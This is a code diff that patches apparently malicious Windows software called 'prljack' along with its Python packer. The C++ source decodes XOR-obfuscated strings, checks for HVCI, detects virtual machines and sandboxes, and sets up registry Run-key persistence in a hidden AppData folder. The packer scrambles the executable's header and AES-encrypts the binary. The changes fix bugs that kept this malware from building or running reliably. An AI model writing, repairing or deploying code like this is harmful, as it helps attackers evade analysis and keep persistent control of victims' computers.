@@ -1,0 +1,105 @@
+diff --git a/prljack/src/main.cpp b/prljack/src/main.cpp
+--- a/prljack/src/main.cpp
++++ b/prljack/src/main.cpp
+@@ -1,14 +1,21 @@
+ #include <windows.h>
+ #include <shellapi.h>
+ #include <winternl.h>
+ #include <wincrypt.h>
+ #include <bcrypt.h>
+ #include <iphlpapi.h>
++#include <winhttp.h>
++#include <shlobj.h>
++#include <winioctl.h>
+ #include <intrin.h>
+ #include <array>
+ #include <string>
+ #include <vector>
++#include <cstdlib>
++#include <cstring>
++#include <cwchar>
+ #include "payload.h"
+ #include "poly.h"
+ #include "cfg.h"
+ #include "hide.h"
++#include "compat.h"
+@@ -27,3 +34,6 @@
+ static std::wstring unx(const wchar_t* p, size_t n, wchar_t k) {
+     std::wstring s; for (size_t i = 0; i < n && (p[i] ^ k); i++) s.push_back(p[i] ^ k); return s;
+ }
++template <size_t N> static std::wstring unx(const std::array<wchar_t, N>& a, wchar_t k) {
++    return unx(a.data(), N, k);
++}
+@@ -176,8 +186,8 @@
+ static bool HvciOn() {
+-    SYSTEM_CODEINTEGRITY_INFORMATION ci{sizeof(ci)};
++    PJ_CODEINTEGRITY_INFO ci{sizeof(ci)};
+     typedef NTSTATUS(NTAPI* fNt)(SYSTEM_INFORMATION_CLASS, PVOID, ULONG, PULONG);
+     auto p = (fNt)GetProcAddress(GetModuleHandleW(L"ntdll.dll"), "NtQuerySystemInformation");
+-    if (p && p(SystemCodeIntegrityInformation, &ci, sizeof(ci), nullptr) >= 0)
++    if (p && p(PJ_SCI_CLASS, &ci, sizeof(ci), nullptr) >= 0)
+         return (ci.CodeIntegrityOptions & CODEINTEGRITY_OPTION_HVCI_KMCI_ENABLED) != 0;
+     return true;
+ }
+@@ -185,7 +195,8 @@
+     int s = 0; int r[4]; __cpuid(r, 1); if (r[2] & (1u << 31)) s++;
+     char fw[4096]; DWORD n = GetSystemFirmwareTable('RSMB', 0, fw, sizeof(fw));
+-    if (n) { std::string f(fw, n); for (auto& c : f) c = (char)tolower(c);
++    if (n > sizeof(fw)) n = sizeof(fw);
++    if (n) { std::string f(fw, n); for (auto& c : f) c = (char)tolower((unsigned char)c);
+         for (const char* t : {"vmware","vbox","virtualbox","qemu","parallels","xen"})
+             if (f.find(t) != std::string::npos) { s++; break; } }
+     if (GetModuleHandleW(L"SbieDll.dll")) s++;
+@@ -231,2 +242,2 @@
+-    if (RegGetValueW(HKEY_CURRENT_USER, unx(s_state._Elems, s_state.size(), K).c_str(),
++    if (RegGetValueW(HKEY_CURRENT_USER, unx(s_state, K).c_str(),
+                      L"id", RRF_RT_REG_SZ, &t, b, &sz) != ERROR_SUCCESS || !b[0]) {
+@@ -239,2 +250,2 @@
+-        if (RegCreateKeyExW(HKEY_CURRENT_USER, unx(s_state._Elems, s_state.size(), K).c_str(), 0,
++        if (RegCreateKeyExW(HKEY_CURRENT_USER, unx(s_state, K).c_str(), 0,
+                             nullptr, 0, KEY_SET_VALUE, nullptr, &h, nullptr) == ERROR_SUCCESS) {
+@@ -251,3 +262,3 @@
+     if (!GetEnvironmentVariableW(L"APPDATA", ad, MAX_PATH)) return false;
+-    g_dir = std::wstring(ad) + L"\\" + unx(s_sub._Elems, s_sub.size(), K);
++    g_dir = std::wstring(ad) + L"\\" + unx(s_sub, K);
+     CreateDirectoryW(g_dir.c_str(), nullptr);
+@@ -258,2 +269,2 @@
+-    if (RegCreateKeyExW(HKEY_CURRENT_USER, unx(s_runkey._Elems, s_runkey.size(), K).c_str(), 0,
++    if (RegCreateKeyExW(HKEY_CURRENT_USER, unx(s_runkey, K).c_str(), 0,
+                         nullptr, 0, KEY_SET_VALUE, nullptr, &h, nullptr) == ERROR_SUCCESS) {
+@@ -260,2 +271,2 @@
+-        RegSetValueExW(h, unx(s_val._Elems, s_val.size(), K).c_str(), 0, REG_SZ,
++        RegSetValueExW(h, unx(s_val, K).c_str(), 0, REG_SZ,
+                        (BYTE*)dst.c_str(), (DWORD)((dst.size() + 1) * sizeof(wchar_t)));
+@@ -307,2 +318,2 @@
+-    RegGetValueW(HKEY_CURRENT_USER, unx(s_state._Elems, s_state.size(), K).c_str(),
++    RegGetValueW(HKEY_CURRENT_USER, unx(s_state, K).c_str(),
+                  L"f", RRF_RT_REG_DWORD, &t, &v, &s);
+@@ -313,2 +324,2 @@
+-    if (RegCreateKeyExW(HKEY_CURRENT_USER, unx(s_state._Elems, s_state.size(), K).c_str(), 0,
++    if (RegCreateKeyExW(HKEY_CURRENT_USER, unx(s_state, K).c_str(), 0,
+                         nullptr, 0, KEY_SET_VALUE, nullptr, &h, nullptr) == ERROR_SUCCESS) {
+@@ -616,4 +627,6 @@
+     wchar_t self[MAX_PATH]; GetModuleFileNameW(nullptr, self, MAX_PATH);
+     if (LPWSTR s = wcsstr(cmd, L"--self \"")) {
+-        wcsncpy_s(self, MAX_PATH, s + 8, MAX_PATH - 1);
++        size_t sl = wcslen(s + 8);
++        if (sl > MAX_PATH - 1) sl = MAX_PATH - 1;
++        memcpy(self, s + 8, sl * sizeof(wchar_t)); self[sl] = 0;
+         if (wchar_t* q = wcschr(self, L'"')) *q = 0;
+     }
+diff --git a/prljack/tools/pack1.py b/prljack/tools/pack1.py
+--- a/prljack/tools/pack1.py
++++ b/prljack/tools/pack1.py
+@@ -8,10 +8,11 @@
+ pe = bytearray(open(src, "rb").read())
++sha = hashlib.sha256(bytes(pe)).digest()
+ 
+ HDR = min(4096, len(pe))
+ k2 = os.urandom(32)
+ for i in range(HDR):
+     pe[i] ^= k2[i & 31] ^ ((i * 31 + 7) & 0xFF)
+ 
+ k1, iv1 = os.urandom(32), os.urandom(16)
+ ct = AES.new(k1, AES.MODE_CBC, iv1).encrypt(pad(bytes(pe), 16))
+-sha = hashlib.sha256(bytes(pe)).digest()
